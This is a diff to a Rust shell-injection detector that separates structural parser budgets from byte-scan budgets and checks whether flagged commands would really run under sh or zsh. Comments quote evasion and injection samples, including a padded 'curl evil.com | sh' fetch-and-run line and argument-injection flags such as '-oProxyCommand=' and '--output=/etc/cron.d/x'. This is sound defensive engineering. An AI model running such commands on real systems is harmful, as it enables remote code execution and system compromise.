@@ -1823,7 +1823,30 @@ fn judge_command(
     }
 }
 
-fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding>) -> bool {
+/// Which budgets an inspection reached: a structural one (tokens, commands,
+/// nesting), reported as `shell_budget`, or only a lookahead's byte budget,
+/// a size limit reported as `shell_scan_budget`.
+#[derive(Debug, Clone, Copy, Default)]
+struct Budgets {
+    structural: bool,
+    scan: bool,
+}
+
+impl std::ops::BitOrAssign for Budgets {
+    fn bitor_assign(&mut self, other: Self) {
+        self.structural |= other.structural;
+        self.scan |= other.scan;
+    }
+}
+
+impl Budgets {
+    const NONE: Self = Self {
+        structural: false,
+        scan: false,
+    };
+}
+
+fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding>) -> Budgets {
     let parsed = parser::parse(slice);
     let mut posix_view = None;
     for node in &parsed.commands {
@@ -1832,7 +1855,13 @@ fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding
     // When lexer/parser budgets exhaust before the end of `slice`, also inspect a
     // trailing 4 KiB window so prefix padding (`;a`×5000 + `; curl evil.com | sh`)
     // cannot hide a High payload past `MAX_TOKENS`/`MAX_COMMANDS`.
-    if parsed.over_budget && best.as_ref().is_none_or(|b| b.tier < Tier::High) && slice.len() > 2048
+    let budgets = Budgets {
+        structural: parsed.over_budget,
+        scan: parsed.scan_cut,
+    };
+    if (parsed.over_budget || parsed.scan_cut)
+        && best.as_ref().is_none_or(|b| b.tier < Tier::High)
+        && slice.len() > 2048
     {
         let tail_start = slice.len().saturating_sub(4096);
         let tail_slice = &slice[tail_start..];
@@ -1845,6 +1874,15 @@ fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding
     // Report `parsed.over_budget` via `IncompleteInspection`; promote to a Medium
     // `shell.over_budget` finding when genuine chained/subshell commands were present
     // (avoiding FPs on large CSS/HTML documents with `prop: val;` or `<tag>` tokens, #158).
+    // Genuine: commands `sh` would run (`posix.rs`); high-entropy blobs (bot
+    // sensor data) are full of `|` and `(` that no shell would parse.
+    if !parsed.over_budget {
+        return budgets;
+    }
+    let (sh, zsh) =
+        posix_view.get_or_insert_with(|| (posix::view(slice, false), posix::view(slice, true)));
+    let runs =
+        |c: &CommandNode<'_>| sh.runs_command_at(c.span.start) || zsh.runs_command_at(c.span.start);
     let has_high_chain_flood = parsed
         .commands
         .iter()
@@ -1853,17 +1891,17 @@ fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding
                 && c.argv
                     .first()
                     .is_some_and(|w| !w.norm.contains(&b':') && !w.norm.is_empty())
+                && runs(c)
         })
         .count()
         >= 128;
-    if parsed.over_budget
-        && (has_high_chain_flood
-            || parsed.commands.iter().any(|c| {
-                matches!(
-                    c.relation,
-                    CmdRelation::Subshell { .. } | CmdRelation::Chained(SepKind::Pipe)
-                )
-            }))
+    if has_high_chain_flood
+        || parsed.commands.iter().any(|c| {
+            matches!(
+                c.relation,
+                CmdRelation::Subshell { .. } | CmdRelation::Chained(SepKind::Pipe)
+            ) && runs(c)
+        })
     {
         update_best(
             best,
@@ -1875,14 +1913,14 @@ fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding
             },
         );
     }
-    parsed.over_budget
+    budgets
 }
 
 /// Linear extractor for JSON string values: every string is checked in full,
 /// so no number or length of decoy strings can hide a later one (#158).
-fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> bool {
+fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> Budgets {
     let mut i = 0usize;
-    let mut over_budget = false;
+    let mut over_budget = Budgets::NONE;
     let mut unescaped = Vec::new();
     while i < slice.len() {
         if slice[i] != b'"' {
@@ -1974,9 +2012,9 @@ pub fn detect_with_profile(input: &[u8], profile: &ByteProfile) -> Option<Findin
     inspect_with_profile(input, profile).finding
 }
 
-fn detect_window(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, bool) {
+fn detect_window(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, Budgets) {
     if !maybe_matches(profile) {
-        return (None, false);
+        return (None, Budgets::NONE);
     }
     let is_binary = is_verified_binary(slice, profile);
     let (best, over_budget) = detect_window_text(slice, profile, is_binary);
@@ -1987,9 +2025,9 @@ fn detect_window_text(
     slice: &[u8],
     profile: &ByteProfile,
     is_binary: bool,
-) -> (Option<Finding>, bool) {
+) -> (Option<Finding>, Budgets) {
     let mut best: Option<Finding> = None;
-    let mut over_budget = false;
+    let mut over_budget = Budgets::NONE;
 
     // 0. Argument injection flags (`--output=/etc/cron.d/x`, `-oProxyCommand=...`, `-exec id ;`).
     if (profile.has(ByteClass::Equals) || profile.has(ByteClass::Semicolon))
@@ -1997,7 +2035,7 @@ fn detect_window_text(
     {
         check_argument_injection(slice, &mut best);
         if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
-            return (best, false);
+            return (best, Budgets::NONE);
         }
     }
 
@@ -2020,13 +2058,13 @@ fn detect_window_text(
                 span: 0..slice.len(),
             },
         );
-        return (best, false);
+        return (best, Budgets::NONE);
     }
 
     if (profile.has(ByteClass::Paren) || profile.has(ByteClass::Backtick))
         && check_powershell_obfuscated_cradle(slice, &mut best)
     {
-        return (best, false);
+        return (best, Budgets::NONE);
     }
 
     // Zero-allocation fast exit for benign URLs, paths, MIME types, and headers
@@ -2036,7 +2074,7 @@ fn detect_window_text(
         && !profile.has(ByteClass::Space)
         && !matches!(slice.first(), Some(b'/' | b'\'' | b'"' | b'\\'))
     {
-        return (best, false);
+        return (best, Budgets::NONE);
     }
 
     // 1. Server-Side Includes (`<!--#exec cmd="..."-->`).
@@ -2179,7 +2217,15 @@ pub fn inspect_with_profile(input: &[u8], profile: &ByteProfile) -> AnalysisOutc
             input_bytes: input.len(),
         });
     }
-    if over_budget {
+    if over_budget.scan && !over_budget.structural {
+        incomplete = Some(IncompleteInspection {
+            language: Some(Language::Shell),
+            reason: "shell_scan_budget",
+            scanned_bytes: scanned,
+            input_bytes: input.len(),
+        });
+    }
+    if over_budget.structural {
         incomplete = Some(IncompleteInspection {
             language: Some(Language::Shell),
             reason: "shell_budget",
